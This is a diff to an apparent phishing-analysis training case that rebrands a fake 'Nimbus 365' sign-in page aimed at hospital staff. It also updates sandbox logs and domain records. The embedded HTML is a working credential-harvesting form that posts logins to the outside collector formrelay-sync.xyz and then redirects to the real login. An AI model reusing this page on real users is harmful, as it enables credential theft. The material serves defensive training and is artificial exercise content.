@@ -19,15 +19,18 @@ export const case_: PhishCase = {
     url: PAGE,
     urlSpot: "s1",
     secure: false,
-    tabTitle: "MedCore Staff Portal - Sign in",
-    favicon: "M",
+    tabTitle: "Sign in | Nimbus 365",
+    favicon: "N",
+    faviconBrand: "nimbus",
+    theme: { page: "#eef2f7", text: "#1f2937", font: "system" },
     arrivedFrom:
       "Check Point URL Filtering on the MedCore gateway: n.smits on WS-NURS-033 (192.168.10.33) opened this page at 09:14 (category Uncategorized, action Accept), " +
       "referred from Outlook on the web, then sent an HTTP POST to formrelay-sync.xyz at 09:15.",
     body: [
-      { t: "logo", spot: "s2", brand: "MedCore", color: "#0f766e", sub: "Staff Portal" },
+      { t: "brandmark", spot: "s2", brand: "nimbus", size: 22 },
+      { t: "p", inl: [{ t: "spot", spot: "s14", text: "MedCore Regional Hospital", bold: true }] },
       { t: "banner", spot: "s3", tone: "info", text: "Your session has expired. Please sign in again to open the shared document." },
-      { t: "h", inl: [{ t: "spot", spot: "s4", text: "Sign in to continue" }] },
+      { t: "h", inl: [{ t: "spot", spot: "s4", text: "Sign in" }] },
       { t: "p", inl: [{ t: "spot", spot: "s5", text: "December shift roster (Cardiology) was shared with you by the Planning Office." }] },
       {
         t: "form", spot: "s7", action: ACTION, submit: "Sign in",
@@ -40,7 +43,7 @@ export const case_: PhishCase = {
       { t: "small", inl: [{ t: "spot", spot: "s11", text: "For help, contact the ICT Service Desk on ext. 2200." }] },
       { t: "hr" },
       { t: "small", inl: [
-        { t: "spot", spot: "s12", text: "© 2025 MedCore Regional Hospital. All rights reserved." },
+        { t: "spot", spot: "s12", text: "© 2025 Nimbus Software Ltd." },
         " ",
         { t: "link", spot: "s13", text: "Privacy", href: PRIVACY },
       ] },
@@ -50,15 +53,16 @@ export const case_: PhishCase = {
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>MedCore Staff Portal - Sign in</title>
+<title>Sign in | Nimbus 365</title>
 <link rel="stylesheet" href="assets/portal.css">
 <link rel="icon" href="assets/favicon.png">
 </head>
 <body>
 <div class="card">
-  <img src="assets/medcore-logo.png" alt="MedCore" class="logo">
+  <img src="assets/n365-logo.svg" alt="Nimbus 365" class="logo">
+  <p class="tenant">MedCore Regional Hospital</p>
   <div class="notice">Your session has expired. Please sign in again to open the shared document.</div>
-  <h1>Sign in to continue</h1>
+  <h1>Sign in</h1>
   <p>December shift roster (Cardiology) was shared with you by the Planning Office.</p>
   <form method="POST" action="http://formrelay-sync.xyz/collect.php?src=mc" id="f">
     <label>Email address</label>
@@ -72,7 +76,7 @@ export const case_: PhishCase = {
   <p><a href="reset.php">Forgot your password?</a></p>
   <p class="small">For help, contact the ICT Service Desk on ext. 2200.</p>
   <hr>
-  <p class="small">&copy; 2025 MedCore Regional Hospital. All rights reserved. <a href="privacy.html">Privacy</a></p>
+  <p class="small">&copy; 2025 Nimbus Software Ltd. <a href="privacy.html">Privacy</a></p>
 </div>
 <script>
   document.getElementById('ua').value = navigator.userAgent;
@@ -85,30 +89,30 @@ export const case_: PhishCase = {
       {
         url: PAGE,
         finalUrl: PAGE,
-        finalTitle: "MedCore Staff Portal - Sign in",
+        finalTitle: "Sign in | Nimbus 365",
         httpRequests: [
           { method: "GET", url: PAGE, status: 200, note: "text/html, 2.4 KB, Server: nginx/1.18.0 (Ubuntu), no TLS" },
           { method: "GET", url: "http://203.0.113.55/medcore/staff/assets/portal.css", status: 200, note: "text/css, 4.0 KB" },
-          { method: "GET", url: "http://203.0.113.55/medcore/staff/assets/medcore-logo.png", status: 200, note: "image/png, 11.2 KB" },
+          { method: "GET", url: "http://203.0.113.55/medcore/staff/assets/n365-logo.svg", status: 200, note: "image/svg+xml, 3.1 KB" },
           { method: "GET", url: "http://203.0.113.55/medcore/staff/assets/favicon.png", status: 200, note: "image/png, 1.1 KB" },
         ],
         formAction: ACTION,
-        screenshotNote: "A sign-in card with the MedCore logo, served over plain HTTP from the IP address 203.0.113.55. The email box holds n.smits@medcorehealth.org; the password box is empty. The address bar shows 'Not secure'.",
+        screenshotNote: "A sign-in card with a blue 'N' logo and the words 'Nimbus 365' and 'MedCore Regional Hospital', served over plain HTTP from the IP address 203.0.113.55. The email box holds n.smits@medcorehealth.org; the password box is empty. The address bar shows 'Not secure'.",
       },
       {
         url: ACTION,
         redirects: [
           { url: ACTION, status: 302 },
-          { url: "https://sso.medcorehealth.org/", status: 200 },
+          { url: "https://login.nimbus365.net/", status: 200 },
         ],
-        finalUrl: "https://sso.medcorehealth.org/",
-        finalTitle: "MedCore Single Sign-On",
+        finalUrl: "https://login.nimbus365.net/",
+        finalTitle: "Sign in | Nimbus 365",
         httpRequests: [
-          { method: "POST", url: ACTION, status: 302, note: "Sandbox test values login=test@example.org, passwd=Test1234; Location: https://sso.medcorehealth.org/" },
-          { method: "GET", url: "https://sso.medcorehealth.org/", status: 200, note: "text/html, 26 KB, MedCore single sign-on page" },
+          { method: "POST", url: ACTION, status: 302, note: "Sandbox test values login=test@example.org, passwd=Test1234; Location: https://login.nimbus365.net/" },
+          { method: "GET", url: "https://login.nimbus365.net/", status: 200, note: "text/html, 26 KB" },
         ],
         screenshotNote:
-          "After the POST the browser is redirected to the MedCore single sign-on page on sso.medcorehealth.org, which shows an empty sign-in form. No message about the first form is shown.",
+          "After the POST the browser is redirected to the Nimbus 365 sign-in page on login.nimbus365.net, which shows an empty sign-in form with the MedCore Regional Hospital name. No message about the first form is shown.",
       },
       {
         url: RESET,
@@ -145,14 +149,16 @@ export const case_: PhishCase = {
         firstSeen: "2026-12-04",
       },
       {
-        domain: "medcorehealth.org",
-        registered: "2003-05-20",
+        domain: "nimbus365.net",
+        registered: "2011-04-12",
         registrar: "MarkMonitor Inc.",
-        registrant: "MedCore Regional Hospital",
-        nameServers: ["ns1-07.azure-dns.com", "ns2-07.azure-dns.net"],
-        mx: ["0 medcorehealth-org.mail.protection.outlook.com"],
-        spf: "v=spf1 include:spf.protection.outlook.com -all",
-        dmarc: "v=DMARC1; p=reject; pct=100; rua=mailto:dmarc-reports@medcorehealth.org",
+        registrant: "Nimbus Software Ltd.",
+        nameServers: ["ns1.nimbus365.net", "ns2.nimbus365.net", "ns3.nimbus365.net"],
+        mx: ["10 inbound.nimbus365.net"],
+        spf: "v=spf1 ip4:192.0.2.96/28 -all",
+        dmarc: "v=DMARC1; p=reject; rua=mailto:dmarc@nimbus365.net",
+        a: ["192.0.2.97"],
+        asn: "AS64620 (Nimbus Software Ltd., IE)",
         reputation: [
           { engine: "Arclight", verdict: "clean" },
           { engine: "Vigilo", verdict: "clean" },
@@ -160,11 +166,11 @@ export const case_: PhishCase = {
           { engine: "Kestrel", verdict: "clean" },
           { engine: "Bastion", verdict: "clean" },
         ],
-        categories: ["Health"],
+        categories: ["Business software", "Email and productivity"],
         cert: {
           issuer: "DigiCert Global G2 TLS RSA SHA256 2020 CA1",
-          subject: "CN=sso.medcorehealth.org",
-          san: ["sso.medcorehealth.org"],
+          subject: "CN=login.nimbus365.net, O=Nimbus Software Ltd., C=IE",
+          san: ["login.nimbus365.net", "*.nimbus365.net"],
           notBefore: "2026-06-02T00:00:00Z",
           notAfter: "2027-06-01T23:59:59Z",
         },
